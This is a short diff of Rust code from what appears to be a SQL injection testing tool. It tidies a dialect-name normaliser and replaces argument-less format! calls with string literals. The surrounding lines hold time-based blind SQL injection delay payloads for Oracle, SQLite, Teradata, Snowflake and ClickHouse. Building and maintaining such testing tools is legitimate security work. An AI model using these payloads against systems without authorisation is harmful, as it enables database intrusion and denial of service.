@@ -79,8 +79,12 @@ pub const PARTIAL_DIALECTS: &[&str] = &["access"];
 
 /// Normalise user input ("Microsoft SQL Server", "Postgres", ...) to a key.
 pub fn normalize_dialect(dbms: &str) -> String {
-    let d = dbms.trim().to_ascii_lowercase();
-    let d = d.replace(' ', "").replace('-', "").replace('_', "");
+    let d: String = dbms
+        .trim()
+        .to_ascii_lowercase()
+        .chars()
+        .filter(|c| !matches!(c, ' ' | '-' | '_'))
+        .collect();
     match d.as_str() {
         "mssql" | "microsoftsqlserver" | "sqlserver" | "microsoft" => "mssql".into(),
         "postgres" | "postgresql" | "pgsql" | "psql" => "postgresql".into(),
@@ -152,7 +156,7 @@ fn delay_expr(dbms: &str, n: u32) -> Vec<String> {
         ],
         "oracle" => vec![
             format!("dbms_pipe.receive_message(('a'),{})", n),
-            format!("1=(CASE WHEN 1=1 THEN 1 ELSE 1/0 END)"),
+            "1=(CASE WHEN 1=1 THEN 1 ELSE 1/0 END)".to_string(),
         ],
         "sqlite" => vec![
             format!("randomblob({})", n * 100_000_000),
@@ -178,7 +182,7 @@ fn delay_expr(dbms: &str, n: u32) -> Vec<String> {
         "teradata" => vec!["1=(SELECT count(*) FROM dbc.tables a, dbc.tables b)".into()],
         "snowflake" => vec![
             format!("1=(SELECT SYSTEM$WAIT({}))", n),
-            format!("1=(SELECT count(*) FROM SNOWFLAKE.INFORMATION_SCHEMA.TABLES a, SNOWFLAKE.INFORMATION_SCHEMA.TABLES b)"),
+            "1=(SELECT count(*) FROM SNOWFLAKE.INFORMATION_SCHEMA.TABLES a, SNOWFLAKE.INFORMATION_SCHEMA.TABLES b)".to_string(),
         ],
         "clickhouse" => vec![
             format!("1=(SELECT sleep({}))", n),
